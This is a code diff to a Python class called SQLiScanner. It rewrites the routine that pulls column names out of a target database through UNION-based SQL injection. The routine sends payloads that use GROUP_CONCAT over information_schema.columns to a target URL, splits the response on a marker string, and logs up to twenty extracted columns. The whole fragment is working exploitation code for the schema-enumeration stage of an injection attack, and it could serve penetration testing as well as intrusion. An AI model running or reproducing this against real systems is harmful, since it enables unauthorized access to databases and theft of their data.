@@ -472,7 +472,8 @@ class SQLiScanner:
             
             for prefix in prefixes:
                 payload_parts = ['NULL'] * col_count
-                payload_parts[0] = 'column_name'
+                # Use GROUP_CONCAT for columns
+                payload_parts[0] = "GROUP_CONCAT(column_name SEPARATOR '|||')"
                 payload_str = ','.join(payload_parts)
                 
                 payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.columns WHERE table_schema='{db_encoded}' AND table_name='{table_encoded}'"
@@ -480,23 +481,22 @@ class SQLiScanner:
                 response = self.session.get(test_url, timeout=self.timeout)
                 
                 if response.status_code == 200:
-                    text = re.sub(r'<[^>]+>', ' ', response.text)
-                    col_matches = re.findall(r'\b([a-zA-Z][a-zA-Z0-9_]{1,64})\b', text)
-                    
-                    html_keywords = ['doctype', 'html', 'head', 'body', 'meta', 'charset', 'utf', 'title', 'script', 'style', 'link', 'href', 'type', 'content']
-                    seen = set()
-                    
-                    for match in col_matches:
-                        if match.lower() not in html_keywords and match not in seen:
-                            columns.append(match)
-                            seen.add(match)
-                            if len(columns) >= 20:
-                                break
-                    
-                    if columns:
-                        break
+                    if '|||' in response.text:
+                        parts = response.text.split('|||')
+                        
+                        for part in parts:
+                            clean = re.sub(r'<[^>]+>', '', part)
+                            col_match = re.search(r'\b([a-zA-Z_][a-zA-Z0-9_]{0,64})\b', clean)
+                            if col_match:
+                                col_name = col_match.group(1)
+                                if len(col_name) >= 2 and col_name not in columns:
+                                    columns.append(col_name)
+                        
+                        if columns:
+                            logger.info(f"    [+] Extracted {len(columns)} columns from '{database}.{table}'")
+                            break
             
-            return columns
+            return columns[:20]
         except Exception as e:
             logger.error(f"Column extraction error: {e}")
             return []
